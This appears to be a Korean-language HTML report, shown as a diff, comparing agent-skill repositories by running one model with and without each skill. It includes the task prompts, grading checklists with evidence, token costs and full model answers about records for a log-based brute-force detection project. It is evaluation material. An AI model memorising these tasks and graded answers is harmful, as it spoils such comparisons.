+<li>실행: <code>pytest tests/test_detect.py</code></li>
+<li>결과: <strong>12개 통과</strong>, <strong>IPv6 주소 파싱 테스트 2개 실패</strong></li>
+</ul>
+<h2>5. 미완 / 열린 이슈</h2>
+<ol>
+<li><strong>IPv6 파싱 실패 (2건).</strong> 실패한 테스트 이름과 원인은 전달받지 못했다. 먼저 pytest를 다시 실행해 확인한다.</li>
+<li><strong>결과 JSON 출력 형식 미정.</strong> 스키마를 정하고 구현해야 한다.</li>
+</ol>
+<h2>6. 중단 지점</h2>
+<p>기본 탐지 로직과 allowlist 분리, 테스트 12개 통과까지 끝냈다. IPv6 파싱 수정과 JSON 출력 설계는 시작 전이거나 진행 중에 끊겼다.</p>
+<h2>7. 권장 다음 단계</h2>
+<ol>
+<li><code>pytest tests/test_detect.py -v</code>로 실패한 2개 테스트와 에러 메시지를 확인한다.</li>
+<li>IPv6 파싱을 수정한다.</li>
+<li>정규식이 IPv4만 가정하고 있는지 확인한다.</li>
+<li><code>::1</code>처럼 압축 표기된 주소와 <code>::ffff:1.2.3.4</code>처럼 IPv4-mapped 주소를 확인한다.</li>
+<li>가능하면 <code>ipaddress</code> 모듈로 정규화한다.</li>
+<li>allowlist 비교 시에도 같은 정규화를 적용한다.</li>
+<li>JSON 출력 형식을 확정한다. 아래는 제안이며 확정된 사항이 아니다.</li>
+<li>IP</li>
+<li>윈도우 내 실패 횟수</li>
+<li>첫 실패 시각과 마지막 실패 시각</li>
+<li>탐지 임계값 (5분 / 10회)</li>
+<li>JSON 출력용 테스트를 추가하고, 전체 테스트가 통과하는지 확인한다.</li>
+</ol>
+<h2>8. 주의사항</h2>
+<ul>
+<li>위 2번 항목의 결정 사항은 사용자 확인 없이 바꾸지 않는다.</li>
+<li>IPv6 수정 후 기존 12개 테스트가 깨지지 않는지 반드시 재확인한다.</li>
+<li><code>allowlist.txt</code>나 실제 로그를 외부로 전송하거나 삭제하는 작업은 사용자 확인 없이 하지 않는다.</li>
+</ul></div></div></details><p class='src'><a href='https://github.com/vshulcz/deja-vu'>https://github.com/vshulcz/deja-vu</a></p></div></section><section class='detail' id='d5' role='dialog' aria-modal='true' aria-labelledby='h5'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>5위 · 하네스 · JavaScript</div><h2 id='h5'>ECC<span class='own'>affaan-m</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>323.6k</b></span><span class='wk' title='이번 주 늘어난 스타'>+4.3k 이번 주</span></div></div><button class='pin' data-name='affaan-m/ECC' data-kw='[&quot;beyond&quot;, &quot;development&quot;, &quot;ecc&quot;, &quot;harness&quot;, &quot;instincts&quot;, &quot;memory&quot;, &quot;optimization&quot;, &quot;performance&quot;, &quot;research-first&quot;, &quot;security&quot;, &quot;system&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>Claude Code 플러그인(ecc@ecc)과 npm 패키지(ecc-universal)로 설치하는 하네스 시스템이다. 스킬, 에이전트, 명령, 플러그인 관리 훅을 한꺼번에 설치하며 Codex 와 Kimi Code 용 안내 설치도 있다. Cursor, Gemini, OpenCode 등은 관리형 어댑터로 지원한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>npx ecc-universal 로 설정 마법사 실행</li><li>Claude Code, Codex, Kimi Code 를 고르는 guided 설치와 --dry-run</li><li>설치 전 범위 충돌을 점검하고 확인 후 변경</li><li>플러그인 설치 방식 하나만 쓰도록 안내(중복 방지)</li><li>초기화·제거 절차와 doctor 점검 명령</li><li>GitHub 앱 ECC Pro 는 비공개 저장소용 유료 호스팅</li></ul><div class='apply' data-name='affaan-m/ECC'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>체크 4/4 → 4/4 (통과 수 같음), 출력 토큰 4,524 → 4,003</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:100%'></i></span><b>4/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:100%'></i></span><b>4/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>세션1·2의 결정과 이유가 실제 기록 예시 파일 내용에 정확히 들어간다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 0001 &#x27;이유: 의존성 최소화&#x27;, 0002 &#x27;필드 단위 매칭으로 오탐 감소&#x27;, 0003 순수 함수 분리. 스킬 적용: 0001 &#x27;의존성을 최소화한다&#x27;, 0002 &#x27;정규식 매칭 오탐이 줄어든다&#x27; + 순수 함수 결정. 단 스킬 없는 답은 0003의 &#x27;테스트 용이, 부작용 격리&#x27;라는 이유를 사용자가 말하지 않았는데 채웠다.</p></details></li><li><span>세션3의 미결 결정(이메일 vs 웹훅)이 선택지·판단 기준과 함께 열린 항목으로 기록된다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 0004 &#x27;Proposed&#x27;, 이메일/웹훅 비교표, &#x27;(미정) TODO: 사용자 확인 후 작성&#x27;. 스킬 적용: 0003 &#x27;Proposed&#x27;, &#x27;판단 기준(확인 필요)&#x27;에 수신 대상·재시도·자격 증명 보관, &#x27;결정: 미정&#x27;.</p></details></li><li><span>다음 세션 시작 시 무엇을 읽고 무엇을 먼저 확인할지 절차가 구체적이다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: AGENTS.md &#x27;시작 시: 1. docs/HANDOFF.md 와 docs/decisions/README.md 를 읽는다&#x27;, HANDOFF의 &#x27;열린 질문&#x27;과 &#x27;다음 세션 첫 작업&#x27;. 스킬 적용: &#x27;Proposed 문서와 최근 LOG 몇 줄을 읽는다&#x27;. 다만 스킬 적용 답은 LOG·STATUS의 위치를 정하지 않았고 첫 작업 목록도 없어 스킬 없는 답보다 덜 구체적이다.</p></details></li><li><span>기록 파일의 위치와 형식이 구체적이다(경로, 항목 구조)</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &#x27;docs/decisions/0001-custom-yaml-rules.md&#x27; 등 트리 구조, 색인 표, HANDOFF.md, AGENTS.md를 모두 제시. 스킬 적용: &#x27;docs/adr/0001-custom-yaml-rule-format.md&#x27;와 ADR 템플릿은 구체적이나 &#x27;`docs/adr/`로 가정&#x27;, &#x27;기존 템플릿에 맞춘다&#x27;로 단서를 달았고 LOG/STATUS 경로는 비어 있다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>이 과제에서는 차이 없음</div><div><b>출력 길이 (비용 참고)</b>4,524 → 4,003 토큰 (-12%)</div><div><b>한계</b>ECC 는 수십 개 스킬 묶음인데 그중 하나만 시험. 스킬 쪽은 승인을 먼저 구하고 보조 파일 경로를 비워 둠. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>컨텍스트·결정 기록 지침이 있으면 여러 세션에 걸친 작업에서 결정과 근거가 구조적으로 남아 같은 논의를 반복하지 않는다.</span><b>과제</b><span>3개 세션에 걸친 탐지 스크립트 프로젝트의 결정 기록 방식과 파일 예시를 만든다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>세션1·2 결정과 이유 정확 기록</li><li>세션3 미결 결정을 선택지·기준과 함께 기록</li><li>다음 세션 시작 절차</li><li>기록 파일 위치와 형식</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>보안 로그 탐지 스크립트 프로젝트를 3개 세션에 걸쳐 진행 중이다. 세션1: Sigma 규칙 포맷 대신 자체 YAML 규칙을 쓰기로 함(이유: 의존성 최소). 세션2: 로그 파서를 정규식에서 구조화 파서(JSON Lines)로 바꿈(이유: 오탐 감소), 규칙 평가는 순수 함수로 분리. 세션3(지금): 알림 전송 방식을 정해야 함(후보: 이메일, 웹훅). 이 상황에서 다음 세션들이 끊기지 않도록 결정 기록을 어떻게 남기고 어떻게 쓸지 실제 파일 내용 예시와 함께 제시하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>결정 기록 체계</h1>
+<h2>1. 파일 구조</h2>
+<pre><code>repo/
+├── AGENTS.md                      # 세션 시작 시 읽을 것 (에이전트 지침)
+└── docs/
+    ├── HANDOFF.md                 # 매 세션 종료 시 덮어쓰는 &quot;현재 상태&quot;
+    └── decisions/
+        ├── README.md              # 결정 색인 (표)
+        ├── 0001-custom-yaml-rules.md
+        ├── 0002-jsonl-structured-parser.md
+        ├── 0003-pure-function-rule-eval.md
+        └── 0004-alert-delivery.md   # 이번 세션, Proposed 상태
+</code></pre>
+<p>원칙은 두 가지다.
+- <strong>결정 = 불변 기록(ADR)</strong>: 번복하려면 기존 파일을 고치지 않고 새 ADR을 쓰고 <code>Supersedes</code>로 연결한다.
+- <strong>현재 상태 = 가변 문서(HANDOFF)</strong>: 매 세션 끝에 덮어쓴다.</p>
+<p>결정 하나당 파일 하나로 둔다. 세션2의 결정은 둘이라 0002와 0003으로 나눴다.</p>
+<hr />
+<h2>2. 파일 내용 예시</h2>
+<h3><code>docs/decisions/README.md</code></h3>
+<pre><code class="language-markdown"># 결정 색인
+
+| ID   | 제목                         | 상태     | 세션 | 비고                |
+|------|------------------------------|----------|------|---------------------|
+| 0001 | 자체 YAML 규칙 포맷 사용     | Accepted | S1   | Sigma 미채택        |
+| 0002 | JSON Lines 구조화 파서       | Accepted | S2   | 정규식 파서 대체    |
+| 0003 | 규칙 평가를 순수 함수로 분리 | Accepted | S2   |                     |
+| 0004 | 알림 전송 방식               | Proposed | S3   | 이메일 vs 웹훅 검토 |
+
+상태: Proposed → Accepted → (Superseded by NNNN | Deprecated)
+</code></pre>
+<h3><code>0001-custom-yaml-rules.md</code></h3>
+<pre><code class="language-markdown"># 0001. 자체 YAML 규칙 포맷 사용
+
+- 상태: Accepted
+- 세션: S1
+- 날짜: YYYY-MM-DD
+
+## 맥락
+탐지 규칙을 파일로 정의해야 한다. 업계 표준인 Sigma 포맷이 후보였다.
+
+## 결정
+Sigma를 쓰지 않고 자체 최소 YAML 스키마를 사용한다.
+
+## 이유
+- 의존성 최소화 (Sigma 변환기/pySigma 불필요)
+
+## 대안
+- Sigma: 기존 규칙 재사용 가능하나 의존성과 포맷 복잡도가 큼 → 기각
+
+## 결과 / 트레이드오프
+- (+) 의존성 적음, 스키마를 우리가 통제
+- (−) 공개 Sigma 규칙을 바로 못 씀. 필요하면 변환기를 별도 작성
+- 재검토 조건: 외부 Sigma 규칙을 대량으로 도입해야 할 때
+</code></pre>
+<h3><code>0002-jsonl-structured-parser.md</code></h3>
+<pre><code class="language-markdown"># 0002. 로그 파서를 정규식에서 JSON Lines 구조화 파서로 변경
+
+- 상태: Accepted
+- 세션: S2
+- 날짜: YYYY-MM-DD
+
+## 맥락
+정규식 파서에서 오탐이 발생했다.
+
+## 결정
+입력 로그를 JSON Lines으로 파싱하고 필드 기반으로 접근한다.
+
+## 이유
+- 필드 단위 매칭으로 오탐 감소
+
+## 결과 / 트레이드오프
+- (+) 오탐 감소, 규칙이 필드명 기준이 됨 (0001의 YAML 스키마와 연결)
+- (−) 입력이 JSONL이 아닌 로그는 사전 변환 필요
+- 영향: 규칙의 조건은 정규식이 아닌 필드 조건으로 작성한다
+</code></pre>
+<h3><code>0003-pure-function-rule-eval.md</code></h3>
+<pre><code class="language-markdown"># 0003. 규칙 평가를 순수 함수로 분리
+
+- 상태: Accepted
+- 세션: S2
+
+## 결정
+`evaluate(rule, event) -&gt; Match | None` 형태의 순수 함수로 두고,
+I/O(파일 읽기, 알림 전송)는 함수 바깥 계층에서 처리한다.
+
+## 이유
+- 테스트 용이, 부작용 격리
+
+## 결과
+- 알림 전송 등 모든 부수효과는 평가 함수 안에 넣지 않는다 (→ 0004에 적용)
+</code></pre>
+<h3><code>0004-alert-delivery.md</code> (이번 세션, 미확정 상태로 기록)</h3>
+<pre><code class="language-markdown"># 0004. 알림 전송 방식
+
+- 상태: Proposed   ← 결정되면 Accepted로 변경하고 &quot;결정&quot; 절을 채운다
+- 세션: S3
+
+## 맥락
+규칙 매칭 결과(Match)를 운영자에게 전달해야 한다.
+제약: 0001의 &quot;의존성 최소&quot;, 0003의 &quot;부수효과는 평가 바깥&quot;.
+
+## 후보
+| 항목            | 이메일 (smtplib)              | 웹훅 (urllib.request)          |
+|-----------------|-------------------------------|--------------------------------|
+| 추가 의존성     | 없음 (표준 라이브러리)        | 없음 (표준 라이브러리)         |
+| 필요한 설정     | SMTP 서버/계정/TLS            | 수신 URL (비밀값으로 관리)     |
+| 실시간성        | 상대적으로 느림               | 빠름                           |
+| 실패 처리       | 큐/재시도 직접 구현           | 재시도/타임아웃 직접 구현      |
+| 구조화 페이로드 | 불리함 (본문 텍스트)          | JSON 그대로 전달 가능          |
+| 확인 필요       | 사내 SMTP 사용 가능 여부      | 수신 측(Slack 등) 존재 여부    |
+
+## 결정
+(미정) TODO: 사용자 확인 후 작성
+
+## 설계 메모 (어느 쪽을 택해도 유지)
+- `Notifier` 인터페이스(`send(alert) -&gt; None`)를 두고 구현체를 교체 가능하게 한다.
+  → 이 결정은 되돌리기 쉬운 결정이 된다.
+- URL/SMTP 자격증명은 코드·저장소에 넣지 않고 환경변수로 받는다.
+
+## 결과 / 재검토 조건
+(결정 후 작성)
+</code></pre>
+<h3><code>docs/HANDOFF.md</code> (매 세션 끝에 덮어쓰기)</h3>
+<pre><code class="language-markdown"># HANDOFF (마지막 갱신: S3)
+
+## 현재 상태
+- 규칙: 자체 YAML 스키마 (ADR-0001)
+- 파서: JSONL 구조화 파서 (ADR-0002)
+- 평가: 순수 함수 `evaluate` (ADR-0003)
+- 알림: 미구현. 방식 미확정 (ADR-0004 Proposed)
+
+## 열린 질문 (사용자 답변 필요)
+1. 사내 SMTP를 쓸 수 있는가? 웹훅 수신처(Slack/Teams/기타)가 있는가?
+2. 알림 중복 억제(같은 규칙 반복 발동)가 필요한가?
+
+## 다음 세션 첫 작업
+1. 열린 질문 답변을 받아 ADR-0004를 Accepted로 확정
+2. `Notifier` 인터페이스 + 선택된 구현체 작성
+3. 전송 실패/타임아웃 처리 테스트 추가
+
+## 다시 논의하지 말 것 (이미 결정됨)
+- Sigma 도입, 정규식 파서 복귀, 평가 함수 내부 I/O
+  (뒤집으려면 새 ADR로 Supersede)
+</code></pre>
+<h3><code>AGENTS.md</code> (에이전트가 매 세션 자동으로 읽도록)</h3>
+<pre><code class="language-markdown">## 세션 프로토콜
+시작 시:
+1. docs/HANDOFF.md 와 docs/decisions/README.md 를 읽는다.
+2. 상태가 Accepted인 ADR과 충돌하는 작업은 하지 않는다.
+   충돌이 필요하면 먼저 사용자에게 알리고 새 ADR(Supersedes)을 제안한다.
+
+작업 중:
+- 구조/기술/방식에 영향을 주는 선택을 하면 ADR을 추가한다.
+  (기준: 되돌리는 데 반나절 이상 걸리거나, 다른 모듈에 제약을 주는 선택)
+- 사용자가 확정하지 않은 사항은 Proposed로 두고 Accepted로 바꾸지 않는다.
+
+종료 시:
+- HANDOFF.md를 갱신한다 (현재 상태 / 열린 질문 / 다음 작업).
+- decisions/README.md 색인을 갱신한다.
+</code></pre>
+<hr />
+<h2>3. 운영 규칙 요약</h2>
+<table>
+<thead>
+<tr>
+<th>상황</th>
+<th>행동</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>새 선택을 함</td>
+<td>새 ADR 추가, 색인 갱신</td>
+</tr>
+<tr>
+<td>결정을 뒤집음</td>
+<td>기존 ADR 상태를 <code>Superseded by 00NN</code>으로 바꾸고, 새 ADR에 <code>Supersedes: 00NN</code> 기재</td>
+</tr>
+<tr>
+<td>세션 종료</td>
+<td>HANDOFF 덮어쓰기 (이력은 git이 보관)</td>
+</tr>
+<tr>
+<td>세션 시작</td>
+<td>HANDOFF → 색인 → 필요한 ADR 순으로만 읽음 (전체 대화 이력 불필요)</td>
+</tr>
+<tr>
+<td>이유를 모름</td>
+<td>ADR에 "이유 미기록"이라고 쓰고 추측으로 채우지 않는다</td>
+</tr>
+</tbody>
+</table>
+<h2>4. 이번 세션(S3)에서의 적용</h2>
+<ul>
+<li>이메일/웹훅 중 어느 쪽인지는 사내 SMTP 사용 가능 여부 등 제가 알 수 없는 정보에 달려 있어서, ADR-0004를 <code>Proposed</code>로 두고 HANDOFF의 열린 질문으로 남겼습니다.</li>
+<li>두 후보 모두 표준 라이브러리만으로 구현되어 0001의 의존성 제약은 판별 기준이 되지 못합니다. 실질적인 판단 기준은 실시간성, 구조화된 페이로드, 운영 환경입니다.</li>
+<li><code>Notifier</code> 인터페이스를 먼저 두면 어느 쪽을 택해도 교체 비용이 작습니다. 결정을 미확정으로 두어도 구현을 막지 않는다는 점이 이 설계의 이점입니다.</li>
+</ul>
+<p>답변을 주시면 ADR-0004의 "결정"과 "결과" 절을 채워 Accepted로 바꾸겠습니다.</p></div><div class='col'><h4>스킬 적용</h4><h1>세션 간 결정 기록 방안</h1>
+<p>아직 파일은 만들지 않았고, 아래는 제안과 예시다. 이 스킬은 새 ADR 위치를 만들거나 쓰기 전에 사용자 승인을 받도록 하고, 이미 있는 ADR 위치와 형식은 그대로 따르라고 한다. 승인해 주면 저장소에 기존 ADR 관례가 있는지 먼저 확인하고, 있으면 그 형식에 맞춰 작성하겠다. 없으면 <code>architecture-decision-records</code> 스킬이 정하는 최소 위치(아래는 <code>docs/adr/</code>로 가정)를 쓴다.</p>
+<h2>1. 무엇을 어디에 남기나</h2>
+<table>
+<thead>
+<tr>
+<th>내용</th>
+<th>위치</th>
+<th>이유</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>되돌리기 어려운 선택과 이유</td>
+<td>ADR (<code>docs/adr/</code>)</td>
+<td>규칙 포맷, 로그 포맷, 알림 채널은 모두 나중에 바꾸기 비싸다</td>
+</tr>
+<tr>
+<td>순수 함수 분리</td>
+<td>ADR 0002의 결과(Consequences)와 코드 구조 문서(MAP)</td>
+<td>독립 ADR까지는 아니고 파서 결정의 귀결로 보는 게 자연스럽다</td>
+</tr>
+<tr>
+<td>결정 확정/대체 사건</td>
+<td>프로젝트 히스토리(LOG) 한 줄</td>
+<td>본문을 복사하지 않고 ADR 링크만 건다</td>
+</tr>
+<tr>
+<td>다음 할 일, 남은 이슈</td>
+<td>기존 트래커나 STATUS</td>
+<td>ADR에 일정이나 상태를 섞지 않는다</td>
+</tr>
+<tr>
+<td><code>CONTEXT.md</code></td>
+<td>지금은 만들지 않음</td>
+<td>"규칙", "탐지", "알림"처럼 반복 설명이 필요한 용어 혼선이 확인되면 그때 제안한다</td>
+</tr>
+</tbody>
+</table>
+<h2>2. 파일 예시</h2>
+<p>아래 내용은 사용자가 준 사실만 담았다. 확인되지 않은 부분은 <code>확인 필요</code>로 표시했다. 형식은 예시이고, 실제로는 저장소의 기존 ADR 템플릿에 맞춘다.</p>
+<h3><code>docs/adr/0001-custom-yaml-rule-format.md</code></h3>
+<pre><code class="language-markdown"># 0001. 탐지 규칙에 Sigma 대신 자체 YAML 포맷을 사용한다
+
+- 상태: Accepted
+- 날짜: &lt;세션1 날짜, 확인 필요&gt;
+
+## 맥락
+보안 로그 탐지 스크립트의 규칙 표현 형식을 정해야 했다.
+
+## 검토한 선택지
+1. Sigma 규칙 포맷
+2. 자체 YAML 규칙 포맷
+
+## 결정
+자체 YAML 규칙 포맷을 쓴다.
+
+## 이유
+- 의존성을 최소화한다.
+
+## 결과
+- (+) 외부 Sigma 도구체인이나 변환기에 묶이지 않는다.
+- (-) 기존 Sigma 규칙 생태계를 직접 재사용할 수 없다.
+- (-) 규칙 스키마를 직접 정의하고 유지해야 한다. 스키마 위치: &lt;확인 필요&gt;
+
+## 재검토 조건
+- Sigma 규칙을 대량으로 가져와야 하는 요구가 생길 때.
+</code></pre>
+<h3><code>docs/adr/0002-jsonl-structured-log-parser.md</code></h3>
+<pre><code class="language-markdown"># 0002. 로그 파서를 정규식에서 JSON Lines 구조화 파서로 교체한다
+
+- 상태: Accepted
+- 날짜: &lt;세션2 날짜, 확인 필요&gt;
+- 관련: 0001
+
+## 맥락
+정규식 기반 파서에서 오탐이 발생했다.
+
+## 결정
+- 입력 로그를 JSON Lines으로 파싱하는 구조화 파서를 쓴다.
+- 규칙 평가는 파싱·입출력과 분리된 순수 함수로 구현한다.
+
+## 이유
+- 필드 단위로 접근하므로 정규식 매칭 오탐이 줄어든다.
+
+## 결과
+- (+) 규칙 평가가 순수 함수라 입력 레코드와 규칙만으로 단위 테스트가 가능하다.
+- (-) 원본 로그가 JSON Lines이어야 한다. 아닌 소스는 사전 변환이 필요하다. 해당 소스 존재 여부: 확인 필요
+</code></pre>
+<h3><code>docs/adr/0003-alert-delivery-channel.md</code></h3>
+<p>세션3은 아직 결정이 없으므로 <code>Proposed</code>로 기록한다. 이렇게 하면 다음 세션이 "논의 중이고 판단 기준은 이것"이라는 점부터 이어받을 수 있다.</p>
+<pre><code class="language-markdown"># 0003. 알림 전송 방식 선택 (이메일 vs 웹훅)
+
+- 상태: Proposed
+- 날짜: &lt;세션3 날짜, 확인 필요&gt;
+- 관련: 0001 (의존성 최소화 원칙), 0002 (순수 함수 평가)
+
+## 맥락
+탐지 결과를 운영자에게 전달할 방식을 정해야 한다.
+
+## 선택지
+1. 이메일
+2. 웹훅
+
+## 판단 기준 (확인 필요)
+- 수신 대상: 사람이 직접 읽는가, 다른 시스템(채팅, 티켓)이 받는가
+- 실패 시 재시도와 중복 알림 방지 요구 수준
+- 자격 증명(SMTP 계정, 웹훅 URL/서명키) 보관 방법
+- 0001의 의존성 최소화 원칙과의 부합 여부
+
+## 구조상 제약
+규칙 평가는 순수 함수(0002)이므로 전송은 평가 바깥의 어댑터로 두고,
+전송 방식을 교체 가능하게 하면 이 결정의 되돌림 비용을 낮출 수 있다.
+
+## 결정
+미정. 위 기준에 대한 답이 확정되면 이 문서를 갱신해 Accepted로 바꾼다.
+</code></pre>
+<h3>히스토리 로그 예시 (기존 LOG 규칙을 따름)</h3>
+<pre><code>&lt;날짜&gt; ADR-0001 Accepted: 자체 YAML 규칙 포맷 → docs/adr/0001-...md
+&lt;날짜&gt; ADR-0002 Accepted: JSON Lines 파서, 순수 함수 평가 → docs/adr/0002-...md
+&lt;날짜&gt; ADR-0003 Proposed: 알림 전송 방식 (이메일 vs 웹훅) → docs/adr/0003-...md
+</code></pre>
+<p>나중에 0003이 확정되면 <code>ADR-0003 Accepted: &lt;선택&gt;</code> 한 줄을 추가한다. 번복할 때는 기존 ADR을 지우지 않고 새 ADR을 만들어 <code>Supersedes 0003</code>으로 연결한 뒤, 이전 문서 상태를 <code>Superseded by 000N</code>으로 바꾼다.</p>
+<h2>3. 다음 세션에서 쓰는 방법</h2>
+<ol>
+<li><strong>시작할 때</strong>: ADR 디렉터리의 <code>Proposed</code> 문서와 최근 LOG 몇 줄을 읽는다. 이것만으로 확정된 것(0001, 0002)과 열린 것(0003)을 구분할 수 있다.</li>
+<li><strong>작업 중</strong>: 코드가 기존 결정과 충돌하면 코드를 바꾸기 전에 해당 ADR을 먼저 확인한다. 이유가 사라졌다면 새 ADR로 대체한다.</li>
+<li><strong>결정이 날 때</strong>: 해당 ADR의 <code>결정</code>과 <code>결과</code>를 채우고 상태를 바꾼 뒤 LOG에 한 줄을 더한다.</li>
+<li><strong>끝낼 때</strong>: 남은 작업(예: 전송 어댑터 구현, 재시도 정책)은 ADR이 아니라 트래커나 STATUS에 적는다.</li>
+</ol>
+<h2>4. 승인 요청과 확인 사항</h2>
+<ul>
+<li><code>docs/adr/</code> 신규 생성과 위 세 파일 작성을 승인해 주겠는가? 저장소에 기존 ADR 위치가 있으면 그 위치를 따른다.</li>
+<li>세션 날짜와 규칙 스키마 위치를 알려 주면 <code>확인 필요</code> 항목을 채우겠다.</li>
+<li>알림 방식은 위 판단 기준(수신 대상, 재시도, 자격 증명 관리)에 대한 답을 받은 뒤 결정을 기록하겠다. 지금 정보로는 어느 쪽이 맞는지 내가 정하지 않았다.</li>
+</ul></div></div></details><p class='src'><a href='https://github.com/affaan-m/ECC'>https://github.com/affaan-m/ECC</a></p></div></section><section class='detail' id='d6' role='dialog' aria-modal='true' aria-labelledby='h6'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>6위 · 스킬 묶음 · JavaScript</div><h2 id='h6'>marketingskills<span class='own'>coreyhaines31</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>66.6k</b></span><span class='wk' title='이번 주 늘어난 스타'>+1.4k 이번 주</span></div></div><button class='pin' data-name='coreyhaines31/marketingskills' data-kw='[&quot;analytics&quot;, &quot;copywriting&quot;, &quot;cro&quot;, &quot;engineering&quot;, &quot;growth&quot;, &quot;marketing&quot;, &quot;marketingskills&quot;, &quot;seo&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>마케팅 작업용 마크다운 스킬 모음이다. product-marketing 스킬을 기반으로 다른 스킬들이 서로 참조한다. Claude Code, Codex, Cursor, Windsurf 와 Agent Skills 규격을 지원하는 에이전트에서 쓴다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>npx skills add 로 전체 또는 일부 설치</li><li>Claude Code 와 Codex 플러그인 마켓플레이스 설치</li><li>CRO·카피라이팅·SEO·분석·가격 등 50여 개 스킬</li><li>v2.0 에서 17개 스킬 이름을 바꿔 옛 폴더 정리가 필요</li><li>마케팅 계정 연결용 도구 설정 가이드 제공</li><li>파트너 연동 일부는 유료 서비스</li></ul><div class='apply' data-name='coreyhaines31/marketingskills'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>체크 3/4 → 3/4 (통과 수 같음), 출력 토큰 849 → 1,800</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:75%'></i></span><b>3/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:75%'></i></span><b>3/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>공지문이 150자 이내이다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없는 답은 공백 포함 약 133자(&quot;약 130자&quot;라는 표기와 비슷). 스킬 적용 답은 약 94자(&quot;약 95자&quot;)로 둘 다 150자 안이다.</p></details></li><li><span>스크립트가 하는 일(5분·10회·JSON 출력)을 구체적 수치로 담는다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;5분 내 로그인 실패가 10회 이상인 IP를 찾아 JSON으로 출력합니다&quot;. 스킬 적용: &quot;5분 안에 로그인 실패가 10회 이상인 IP를 찾아 JSON으로 출력합니다&quot;.</p></details></li><li><span>독자가 바로 할 행동(실행 방법 또는 링크 위치)이 들어있다</span><span class='dot n'>✕</span><span class='dot n'>✕</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없는 답은 &quot;바로 실행할 수 있습니다&quot;라고만 하고 명령어나 링크가 없다. 스킬 적용 답도 &quot;설치 없이 python만 있으면 실행됩니다&quot;에서 그치며, 참고란에서 &quot;저장소 링크 또는 실행 명령 예시&quot;가 빠졌다고 직접 밝힌다.</p></details></li><li><span>제목이 서로 다른 접근 3안이다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 공유 안내형 / 파일명·방식형 / 설치 불필요 혜택형. 스킬 적용: &quot;SSH 무차별 대입 탐지 스크립트 (detect_bruteforce.py)&quot;(이름형), &quot;…시도 IP 찾기&quot;(목적형), &quot;5분 내 로그인 실패 10회 이상 IP 추출&quot;(기준 수치형). 스킬 적용 답은 1·2안이 비슷한 편이지만 접근은 구분된다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>통과 수가 같고 출력이 늘어 이 과제만으로는 근거 없음</div><div><b>출력 길이 (비용 참고)</b>849 → 1,800 토큰 (+112%)</div><div><b>한계</b>사용자의 보안 업무와 거리가 있는 스킬이라 문서 작성 과제로만 시험. 양쪽 다 실행 방법이나 링크가 빠짐. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>카피라이팅 지침이 있으면 탐지 스크립트 소개 공지가 더 구체적이고 